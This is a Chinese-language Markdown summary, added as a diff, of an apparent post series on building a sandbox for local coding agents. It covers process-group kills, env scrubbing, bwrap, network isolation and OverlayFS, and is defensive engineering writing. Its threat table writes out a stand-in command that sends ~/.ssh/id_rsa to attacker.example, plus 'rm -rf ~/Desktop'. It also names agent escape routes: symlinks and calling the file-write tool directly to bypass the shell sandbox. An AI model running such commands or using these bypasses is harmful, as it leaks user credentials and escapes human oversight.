@@ -1,0 +1,102 @@
+# Agent Sandbox 的七道锁：一篇推文的干货提炼
+
+> 来源：X @antiAIvo（纳米AI），2026-12-17，EP.08 收官篇，原文为长文《从零设计一个 Agent Sandbox》系列第 8 篇。
+> 抓取时互动：134 赞 / 18 转发 / 1.0 万浏览。链接：https://x.com/antiAIvo/status/2133530846607077652
+> 说明：以下为原文观点的结构化提炼，标注「补充」的部分是我的延伸，不是作者原话。
+
+## 一句话结论
+
+**沙箱的价值不在"事后一键还原"，而在"执行那一刻也越不过线"；而且只需要锁住"跑命令的那双手"，不必把整个 Agent 关进去。**
+
+原文用一条主线串起前 7 篇：假设你让本地 Coding Agent 执行一条命令，从裸跑开始，一层层加锁，看每层到底堵住了什么、又为什么会自然引出下一层。
+
+---
+
+## 一、七道锁：顺序本身就是设计逻辑
+
+| # | 防线 | 堵住的漏洞 | 关键实现 |
+|---|---|---|---|
+| 1 | **划清范围** | 把沙箱当"快照还原"，或把整个 Agent 关进去 | 实时边界；只隔离 bash/pytest/python 这类执行层，主进程仍负责联网调模型、管上下文 |
+| 2 | **进程组** | `sh -c "sleep 100 &"` 派生的孙进程变孤儿，杀外层壳杀不干净 | `spawn(detached:true)` 独立进程组 + `kill(-pid)` 整组杀；SIGTERM 留几百毫秒，再 SIGKILL |
+| 3 | **环境变量清洗** | 子进程整表继承 `process.env`，一句 `env` 就看光 API Key | 启动前剥离敏感变量，只按白名单塞回 `PATH`/`HOME`（DeepSeek Harness 的做法叫 `scrubbedParentEnv`） |
+| 4 | **Mount + Namespace** | 代码层路径校验拦不住 bash 调系统调用删文件 | 挂载决定目录以什么权限映射到哪；Namespace 给子进程独立目录树/网络/进程号视图 |
+| 5 | **bwrap 两扇门** | 全盘可写 → `rm -rf ~/Desktop` | `--ro-bind / /` 全盘只读，再 `--bind /my-project /my-project` 单开项目可写门 |
+| 6 | **断网 + 出口代理** | 只读锁不住"读出来发走"：`http POST https://attacker.example < ~/.ssh/id_rsa` | `--unshare-net` 断直连；需要装依赖时走宿主侧 Egress Proxy，做域名白名单 + 凭据外置注入 |
+| 7 | **OverlayFS 还原** | 项目目录可写 = 可删，`--bind` 拦不住 | A 只读原稿 + B 空的上层 + C 合并视图；写时复制、删除打 whiteout；`umount C` 即可丢弃或合并 |
+
+### 第 5 步的三个生产坑（原文最值钱的一段）
+
+1. **容器里 bwrap 会罢工**：很多云主机/Docker 默认禁用 User Namespace。要做跨平台降级链——Linux 优先 bwrap，受限时切 **Landlock**（不需要 namespace、不需要 root）；macOS 切系统自带 **Seatbelt**（sandbox-exec）；Windows 走**受限令牌 + 动态 ACL**。
+2. **软链接"暗度陈仓" + 内置工具走后门**：项目里放一个指向 `~/.ssh` 的软链接，或 AI 绕开 bash 直接调主进程的 `write_file`，都能穿透。必须先做物理路径规范化（canonicalPath 拆穿软链接），并让 Shell 沙箱与进程内文件工具**共用同一份可写白名单**。
+3. **"装了"不等于"能用"，静默降级最危险**：启动前真跑一次空命令探针，坚持 **Fail-Closed**——探针失败直接拒绝执行，绝不悄悄退化成裸跑。
+
+### 第 6 步的诚实边界
+
+只要依赖云端大模型，就**不存在 100% 物理封闭**。沙箱能做的是把信任边界缩到最小、对沙箱隐藏 `~/.ssh`/`~/.aws` 这类目录；真正需要跨界的动作，最后一道闸门只能交给人。
+
+---
+
+## 二、一条命令的完整生命周期（6 步）
+
+以 `python fix.py` 为例，宿主机实际走完：
+
+1. **入口校验**：对工作目录做 canonicalPath 规范化，拆穿软链接，确认没越出白名单。
+2. **探针与后端选择**：按 OS 选隔离后端（bwrap / Landlock / Seatbelt / 受限令牌+ACL），探针失败即 Fail-Closed。
+3. **内存清洗**：拷贝 `process.env`，剔除模型 Key 与内部凭据，只留白名单变量；若启用代理，写入本地代理地址。
+4. **独立进程组拉起**：`detached:true`，一次性套上全盘只读 + 项目可写（或 OverlayFS 临时层）+ `--unshare-net`。
+5. **受控运行与审计**：越界被内核拦、外连报 `Network is unreachable`、白名单内的安装/请求走出口代理注入凭据后转发。
+6. **收尾**：`kill(-pid)`（TERM → KILL）确保无孤儿；stdout 回给模型；OverlayFS 决定丢弃临时层还是合并回原目录。
+
+---
+
+## 三、选型对照表
+
+| 场景 | 底层机制 | 说明 |
+|---|---|---|
+| Linux 本地 Agent | bwrap（Mount+Namespace），受限降级 Landlock | 毫秒级启动、零虚拟化开销；适合本地 Coding Agent |
+| macOS 本地 Agent | Seatbelt（sandbox-exec） | 系统原生，规则文件限制目录与网络 |
+| Windows 本地 Agent | 受限令牌 + 动态目录 ACL | 顺 Windows 权限模型收窄访问范围 |
+| 单机一键还原 | OverlayFS 或 Docker | 改动落临时层，跑完清零 |
+| 云端多租户 | Firecracker MicroVM 或 gVisor | 不与宿主共享内核，防内核漏洞逃逸（如 E2B） |
+
+---
+
+## 四、四阶段落地（按投入产出比）
+
+1. **先止血**：进程组强杀 + 环境变量清洗。改动不到百行，先堵孤儿进程和密钥透传。
+2. **锁硬盘**：接轻量只读隔离（bwrap/Landlock/Seatbelt），做软链接规范化 + Fail-Closed 探针。
+3. **管网络**：默认 `--unshare-net`，按需补出口代理与域名白名单，顺手藏掉 `~/.ssh`、`~/.aws`。
+4. **做还原/上云**：本地开发 git 通常够用；要无痕还原再上 OverlayFS/Docker；对外开放多租户直接 Firecracker/gVisor，别拿普通 Docker 硬扛。
+
+---
+
+## 五、三个反直觉点
+
+- **还原不是沙箱的核心**：删完再还原，密钥已经发出去了。实时边界优先。
+- **文件只读拦不住泄密**：不修改文件也能把内容读走，网络面必须单独封。
+- **"装了工具"≠"有隔离"**：容器里 bwrap 经常起不来，静默降级等于没有沙箱；必须探针 + Fail-Closed。
+
+原文收尾的判断也值得记：沙箱没有新算法，本质是系统安全的"防守堵漏"；底层原理几十年前的《操作系统》《计算机安全》就讲透了，只是 Agent 把一个不可信的"动手能力"放进了电脑，把老手艺重新推到台前。
+
+---
+
+## 六、映射到 windows-agent-toolkit（补充，非原文）
+
+这篇的 Linux 侧可以直接照搬思路，Windows 侧原文只有一行，实际落地要补四个对应物：
+
+| Linux 原语 | Windows 对应 | 备注 |
+|---|---|---|
+| 进程组 + `kill(-pid)` | **Job Object** + `JOB_OBJECT_LIMIT_KILL_ON_JOB_CLOSE` | Windows 没有 POSIX 进程组；Job 才能可靠杀整棵进程树 |
+| Mount Namespace + ro-bind | **受限令牌 / AppContainer + 目录 ACL** | 没有挂载命名空间，只能靠令牌收权 + ACL 收范围 |
+| `--unshare-net` | **WFP 过滤 / 防火墙按进程规则** | 比 Linux 麻烦，且要防回环代理绕过 |
+| OverlayFS | **VHDX differencing disk**（或 VSS） | 最接近"临时层 + 一键丢弃"，但挂载成本高，不适合每条命令 |
+
+另外两个 Windows 特有逃逸面，原文没提但你的 toolkit 会遇到：**注册表（HKLM）与命名管道/COM**——ACL 只保护文件，不保护这些。
+
+---
+
+## 七、如果只做 3 件事
+
+1. 先加**进程组强杀 + 环境变量清洗**，这是投入最小、收益最直接的两道锁。
+2. 文件隔离坚持**"规范化路径 + 共享白名单 + Fail-Closed 探针"**三件套，缺一个都等于没锁。
+3. 默认**断网**，需要联网时走宿主侧代理做域名白名单与凭据注入；别指望只读文件系统能防泄密。
